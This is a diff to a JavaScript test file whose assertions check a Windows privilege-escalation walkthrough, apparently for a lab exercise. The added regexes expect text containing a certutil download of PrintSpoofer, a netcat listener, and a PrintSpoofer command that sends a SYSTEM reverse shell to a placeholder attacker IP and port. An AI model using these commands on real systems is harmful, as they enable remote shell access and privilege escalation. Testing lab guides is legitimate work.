@@ -380,6 +380,14 @@ test("restricted service accounts recover their default token before impersonati
   assert.match(impersonate.working, /certutil\.exe -urlcache -split -f.*<PRINTSPOOFER_PATH>/);
   assert.match(impersonate.working, /SHA-256 exactly matches the Kali\s+value/);
   assert.match(impersonate.working, /"<PRINTSPOOFER_PATH>" -i -c cmd\.exe/);
+  assert.match(impersonate.working, /Do not use `-i` from a basic reverse shell/);
+  assert.match(impersonate.working, /original shell and child can both consume commands/);
+  assert.match(impersonate.working, /<SYSTEM_PORT>.*differ from the current reverse-shell port/);
+  assert.match(impersonate.working, /<NC_PATH>.*full target path.*supports `-e`/);
+  assert.match(impersonate.working, /if exist "<NC_PATH>" \(echo FOUND\)/);
+  assert.match(impersonate.working, /rlwrap nc -lvnp <SYSTEM_PORT>/);
+  assert.match(impersonate.working, /"<PRINTSPOOFER_PATH>" -c "<NC_PATH> <KALI_IP> <SYSTEM_PORT> -e cmd\.exe"/);
+  assert.match(impersonate.working, /Separate callback reports SYSTEM.*\*\*WIN-01\*\*/);
 });
 
 test("the Windows privilege lane explains where evidence placeholders come from", async () => {
